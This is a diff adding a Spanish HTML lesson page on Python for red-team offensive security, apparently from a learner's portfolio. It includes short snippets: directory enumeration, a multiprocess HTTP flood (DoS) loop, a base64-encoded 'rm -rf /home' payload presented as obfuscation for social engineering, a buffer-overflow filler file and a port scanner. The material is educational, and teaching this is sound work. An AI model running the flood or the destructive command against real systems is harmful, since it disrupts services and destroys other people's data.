@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Tema 12: Python en Red Team y Ciberseguridad Ofensiva</title>
+  <style>
+    body { font-family: 'Segoe UI', sans-serif; margin: 40px; background: #f9f9f9; color: #111; line-height: 1.8; }
+    h1, h2, h3 { color: #b71c1c; }
+    code { background: #eee; padding: 2px 6px; border-radius: 4px; font-family: monospace; }
+    pre { background: #f0f0f0; padding: 12px; border-left: 4px solid #b71c1c; overflow-x: auto; border-radius: 5px; }
+    section { margin-bottom: 50px; }
+    .redbox { background-color: #fdecea; border-left: 6px solid #b71c1c; padding: 15px; border-radius: 5px; margin-top: 30px; }
+  </style>
+</head>
+<body>
+  <h1>Tema 12: Python en Ciberseguridad Ofensiva (Red Team)</h1>
+
+  <section>
+    <h2>12.1 ¿Por qué es útil saber Python en Red Team?</h2>
+    <ul>
+      <li>🛠️ Permite crear herramientas personalizadas adaptadas a entornos específicos.</li>
+      <li>📦 Integra fácilmente con sistemas, redes y servicios mediante módulos estándar.</li>
+      <li>🚨 Facilita la automatización de pruebas, recolección de info y explotación.</li>
+      <li>🧠 Lenguaje simple, legible y con gran comunidad.</li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>12.2 Automatización de tareas ofensivas</h2>
+    <p>Python puede automatizar desde escaneos hasta movimientos laterales:</p>
+    <pre><code># Enumerar directorios públicos desde wordlist
+import requests
+
+url = "http://victima.local/"
+with open("wordlist.txt") as f:
+    for linea in f:
+        objetivo = url + linea.strip()
+        r = requests.get(objetivo)
+        if r.status_code == 200:
+            print("[+] Encontrado:", objetivo)</code></pre>
+  </section>
+
+  <section>
+    <h2>12.3 Pruebas de stress y DoS</h2>
+    <pre><code># Ejemplo de ataque de peticiones múltiples
+import multiprocessing
+import requests
+
+def ataque(url):
+    while True:
+        try:
+            requests.get(url)
+        except: pass
+
+for _ in range(multiprocessing.cpu_count()):
+    p = multiprocessing.Process(target=ataque, args=("http://objetivo",))
+    p.start()</code></pre>
+    <p><strong>⚠️ Advertencia:</strong> solo ejecutar en entornos de laboratorio o con autorización.</p>
+  </section>
+
+  <section>
+    <h2>12.4 Validación de input</h2>
+    <p>Evitar fallos o inyecciones mediante validaciones:</p>
+    <pre><code>user_input = input("IP objetivo: ")
+if user_input.count(".") != 3:
+    print("Formato no válido")</code></pre>
+  </section>
+
+  <section>
+    <h2>12.5 Manipulación de strings para ingeniería social</h2>
+    <ul>
+      <li>Codificar payloads</li>
+      <li>Ofuscar comandos</li>
+      <li>Simular archivos o nombres con técnicas de confusión</li>
+    </ul>
+    <pre><code>import base64
+
+cmd = "rm -rf /home"
+b64 = base64.b64encode(cmd.encode()).decode()
+print("Payload codificado:", b64)</code></pre>
+  </section>
+
+  <section>
+    <h2>12.6 Control de errores y detección de fallos críticos</h2>
+    <p>Evitar que el código falle o quede expuesto por excepciones:</p>
+    <pre><code>try:
+    ejecutar_payload()
+except Exception as e:
+    log_error(str(e))</code></pre>
+  </section>
+
+  <section>
+    <h2>12.7 Overflow y explotación</h2>
+    <p>Python permite automatizar pruebas de overflow contra sistemas vulnerables:</p>
+    <pre><code>payload = b"A" * 3000
+with open("overflow.txt", "wb") as f:
+    f.write(payload)</code></pre>
+    <p>Luego se puede inyectar este archivo en la app objetivo.</p>
+  </section>
+
+  <section>
+    <h2>12.8 Uso de slicing en análisis</h2>
+    <p>Revisar logs, respuestas o cadenas sospechosas:</p>
+    <pre><code>token = "auth=234234token1234=="
+print("Token limpio:", token[5:-2])</code></pre>
+  </section>
+
+  <section>
+    <h2>12.9 Creación de herramientas propias</h2>
+    <p>Python permite crear herramientas completas para pentesting:</p>
+    <ul>
+      <li>Escáner de puertos</li>
+      <li>Cracker de contraseñas</li>
+      <li>Exfiltrador de archivos</li>
+      <li>Sniffer de red (usando <code>scapy</code>)</li>
+    </ul>
+    <pre><code>def escanear_puertos(ip):
+    for puerto in range(20, 100):
+        sock = socket.socket()
+        if sock.connect_ex((ip, puerto)) == 0:
+            print("[+] Abierto:", puerto)</code></pre>
+  </section>
+
+  <section>
+    <h2>12.10 Manejo de grandes volúmenes de datos</h2>
+    <p>Al parsear logs, tráfico o registros, Python es ideal para filtrar, resumir y exportar:</p>
+    <pre><code># Filtrar logs con palabra clave
+with open("logs.txt") as f:
+    errores = [l for l in f if "fail" in l.lower()]
+    print("Errores encontrados:", len(errores))</code></pre>
+  </section>
+
+  <section class="redbox">
+    <h2>Conclusión</h2>
+    <p>Python es una herramienta clave para el Red Team. Su simplicidad, potencia y flexibilidad lo convierten en un lenguaje imprescindible para automatizar ataques éticos, diseñar pruebas ofensivas o generar inteligencia desde resultados obtenidos.</p>
+    <p>El dominio de estas técnicas forma parte esencial del perfil profesional de un ethical hacker avanzado.</p>
+  </section>
+   <p><strong>
+© 2026 [sualba.dev] Todos los derechos reservados
+
+Este material forma parte de mi portfolio profesional y ha sido desarrollado como parte de mi formación en ciberseguridad. 
+</strong></p>
+</body>
+</html>
